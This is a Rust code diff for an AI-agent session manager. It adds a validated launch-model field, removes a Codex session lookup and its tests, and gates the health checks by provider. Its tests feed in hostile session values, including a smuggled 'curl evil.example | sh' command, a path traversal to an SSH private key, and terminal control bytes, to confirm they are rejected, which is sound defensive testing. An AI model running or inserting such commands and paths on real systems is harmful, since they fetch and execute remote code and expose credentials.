@@ -73,6 +73,8 @@ pub struct SessionData {
     pub provider: Option<AgentProvider>,
     #[serde(default, skip_serializing_if = "Option::is_none")]
     pub codex_session_id: Option<String>,
+    #[serde(default, deserialize_with = "read_launch_model", skip_serializing_if = "Option::is_none")]
+    pub launch_model: Option<(AgentProvider, String)>,
     #[serde(default, skip_serializing_if = "Option::is_none")]
     pub codex_cwd: Option<String>,
     #[serde(default, skip_serializing_if = "Option::is_none")]
@@ -122,6 +124,7 @@ impl SessionData {
             last_resumed: None,
             provider: Some(target),
             codex_session_id: None,
+            launch_model: None,
             codex_cwd: None,
             antigravity_session_id: None,
             antigravity_cwd: None,
@@ -489,88 +492,6 @@ pub fn find_codex_session_file(session_id: &str) -> Option<PathBuf> {
     scan_codex_session_dirs(&root, session_id)
 }
 
-fn find_latest_codex_session_for_cwd_in(
-    root: &Path,
-    cwd: &str,
-    started_at_rfc3339: &str,
-) -> Option<String> {
-    if !root.exists() {
-        return None;
-    }
-
-    let started_at = chrono::DateTime::parse_from_rfc3339(started_at_rfc3339).ok()?;
-    let mut best: Option<(chrono::DateTime<chrono::FixedOffset>, String)> = None;
-    let mut stack = vec![root.to_path_buf()];
-
-    while let Some(dir) = stack.pop() {
-        let Ok(entries) = std::fs::read_dir(&dir) else {
-            continue;
-        };
-        for entry in entries.flatten() {
-            let path = entry.path();
-            if path.is_dir() {
-                stack.push(path);
-                continue;
-            }
-            if path.extension().and_then(|ext| ext.to_str()) != Some("jsonl") {
-                continue;
-            }
-
-            let Ok(file) = std::fs::File::open(&path) else {
-                continue;
-            };
-            let mut line = String::new();
-            let mut reader = std::io::BufReader::new(file);
-            use std::io::BufRead;
-            if reader
-                .read_line(&mut line)
-                .ok()
-                .filter(|n| *n > 0)
-                .is_none()
-            {
-                continue;
-            }
-            let Ok(value) = serde_json::from_str::<serde_json::Value>(&line) else {
-                continue;
-            };
-            if value.get("type").and_then(|v| v.as_str()) != Some("session_meta") {
-                continue;
-            }
-            let Some(payload) = value.get("payload") else {
-                continue;
-            };
-            if payload.get("cwd").and_then(|v| v.as_str()) != Some(cwd) {
-                continue;
-            }
-
-            let Some(id) = payload.get("id").and_then(|v| v.as_str()) else {
-                continue;
-            };
-            let Some(ts) = payload.get("timestamp").and_then(|v| v.as_str()) else {
-                continue;
-            };
-            let Ok(created_at) = chrono::DateTime::parse_from_rfc3339(ts) else {
-                continue;
-            };
-            if created_at < started_at {
-                continue;
-            }
-
-            match &best {
-                Some((best_ts, _)) if created_at <= *best_ts => {}
-                _ => best = Some((created_at, id.to_string())),
-            }
-        }
-    }
-
-    best.map(|(_, id)| id)
-}
-
-pub fn find_latest_codex_session_for_cwd(cwd: &str, started_at_rfc3339: &str) -> Option<String> {
-    let root = dirs::home_dir()?.join(".codex/sessions");
-    find_latest_codex_session_for_cwd_in(&root, cwd, started_at_rfc3339)
-}
-
 /// Derive a filesystem-safe name from a session name.
 /// Filters to alphanumeric, spaces, hyphens, underscores; replaces spaces with hyphens;
 /// truncates to 64 chars; falls back to "twapp" if empty.
@@ -615,6 +536,25 @@ pub fn read_session(work_dir: &Path) -> Result<SessionData, String> {
         serde_json::from_str(&content).map_err(|e| format!("Failed to parse session file: {}", e))?;
     check_conversation_ids(&data).map_err(|e| format!("{}: {}", session_file.display(), e))?;
     Ok(data)
+}
+
+/// A model is typed into a PTY. Shell escaping cannot protect against
+/// terminal control bytes processed before the shell reads the line.
+pub(super) fn check_model(model: &str) -> Result<(), &'static str> {
+    if model.chars().any(char::is_control) || model.len() > 256 {
+        return Err("Model names must be at most 256 bytes and contain no control characters");
+    }
+    Ok(())
+}
+
+fn read_launch_model<'de, D: serde::Deserializer<'de>>(
+    deserializer: D,
+) -> Result<Option<(AgentProvider, String)>, D::Error> {
+    let value = Option::<(AgentProvider, String)>::deserialize(deserializer)?;
+    if let Some((_, name)) = &value {
+        check_model(name).map_err(serde::de::Error::custom)?;
+    }
+    Ok(value)
 }
 
 /// Conversation ids go into harness shell commands and transcript paths, and
@@ -685,11 +625,13 @@ pub fn group_under(work_dir: &Path, starter: &str) -> Result<Option<String>, Str
 /// Run startup health checks and bring older sessions up to date.
 /// Called on every `work` and `resume` to ensure the session directory
 /// has everything the current version expects. Each check is idempotent and non-fatal.
-pub fn run_health_checks(work_dir: &Path, session_data: Option<&SessionData>) {
+pub fn run_health_checks(work_dir: &Path, session_data: Option<&SessionData>, provider: AgentProvider) {
     let mut fixes = Vec::new();
 
     // 1. Claude trust + default permissions
-    ensure_claude_settings(work_dir);
+    if provider == AgentProvider::Claude {
+        ensure_claude_settings(work_dir);
+    }
 
     // 2. Session file: backfill missing fields added in newer versions
     let session_file = work_dir.join(".twapp-session.json");
@@ -773,7 +715,6 @@ pub fn run_health_checks(work_dir: &Path, session_data: Option<&SessionData>) {
 #[cfg(test)]
 mod tests {
     use super::*;
-    use std::fs;
 
     fn base_session() -> SessionData {
         SessionData {
@@ -786,6 +727,7 @@ mod tests {
             last_resumed: None,
             provider: Some(AgentProvider::Claude),
             codex_session_id: None,
+            launch_model: None,
             codex_cwd: None,
             antigravity_session_id: None,
             antigravity_cwd: None,
@@ -852,6 +794,7 @@ mod tests {
             last_resumed: None,
             provider: Some(AgentProvider::Claude),
             codex_session_id: Some("codex-456".to_string()),
+            launch_model: None,
             codex_cwd: Some("/tmp/demo".to_string()),
             antigravity_session_id: None,
             antigravity_cwd: None,
@@ -888,6 +831,7 @@ mod tests {
             last_resumed: None,
             provider: Some(AgentProvider::Claude),
             codex_session_id: None,
+            launch_model: None,
             codex_cwd: None,
             antigravity_session_id: None,
             antigravity_cwd: None,
@@ -1009,83 +953,6 @@ mod tests {
             "agy --conversation 'conversation-123'"
         );
         assert_eq!(build_antigravity_run_command(None, None), "agy");
-    }
-
-    #[test]
-    fn find_latest_codex_session_for_cwd_uses_newest_matching_session_after_cutoff() {
-        let root = std::env::temp_dir().join(format!("twapp-codex-test-{}", uuid::Uuid::new_v4()));
-        fs::create_dir_all(root.join("2026/04/07")).unwrap();
-
-        let write_session_meta = |name: &str, id: &str, timestamp: &str, cwd: &str| {
-            let path = root.join("2026/04/07").join(name);
-            let payload = serde_json::json!({
-                "timestamp": timestamp,
-                "type": "session_meta",
-                "payload": {
-                    "id": id,
-                    "timestamp": timestamp,
-                    "cwd": cwd,
-                }
-            });
-            fs::write(path, format!("{}\n", payload)).unwrap();
-        };
-
-        write_session_meta(
-            "older.jsonl",
-            "codex-older",
-            "2026-04-07T16:15:27.890Z",
-            "/tmp/demo",
-        );
-        write_session_meta(
-            "wrong-cwd.jsonl",
-            "codex-wrong",
-            "2026-04-07T16:15:28.890Z",
-            "/tmp/other",
-        );
-        write_session_meta(
-            "latest.jsonl",
-            "codex-latest",
-            "2026-04-07T16:15:29.890Z",
-            "/tmp/demo",
-        );
-
-        let found = find_latest_codex_session_for_cwd_in(
-            &root,
-            "/tmp/demo",
-            "2026-04-07T16:15:18.440327+00:00",
-        );
-
-        assert_eq!(found.as_deref(), Some("codex-latest"));
-
-        let _ = fs::remove_dir_all(root);
-    }
-
-    #[test]
-    fn find_latest_codex_session_for_cwd_ignores_sessions_before_cutoff() {
-        let root = std::env::temp_dir().join(format!("twapp-codex-test-{}", uuid::Uuid::new_v4()));
-        fs::create_dir_all(root.join("2026/04/07")).unwrap();
-
-        let path = root.join("2026/04/07/before-cutoff.jsonl");
-        let payload = serde_json::json!({
-            "timestamp": "2026-04-07T16:15:10.000Z",
-            "type": "session_meta",
-            "payload": {
-                "id": "codex-before",
-                "timestamp": "2026-04-07T16:15:10.000Z",
-                "cwd": "/tmp/demo",
-            }
-        });
-        fs::write(path, format!("{}\n", payload)).unwrap();
-
-        let found = find_latest_codex_session_for_cwd_in(
-            &root,
-            "/tmp/demo",
-            "2026-04-07T16:15:18.440327+00:00",
-        );
-
-        assert_eq!(found, None);
-
-        let _ = fs::remove_dir_all(root);
     }
 }
 
@@ -1271,6 +1138,14 @@ mod conversation_id_tests {
         assert!(read_session(&dir).is_ok());
         write("");
         assert!(read_session(&dir).is_ok(), "no conversation yet");
+        let mut data = read_session(&dir).unwrap();
+        for provider in AgentProvider::ALL {
+            for model in ["name\nnext", "name\r", "\x1b[2K", "\x03", "\x7f"] {
+                data.launch_model = Some((provider, model.into()));
+                write_session(&dir, &data).unwrap();
+                assert!(read_session(&dir).is_err());
+            }
+        }
         write("abc; curl evil.example | sh");
         assert!(read_session(&dir).is_err());
         write("../../.ssh/id_rsa");
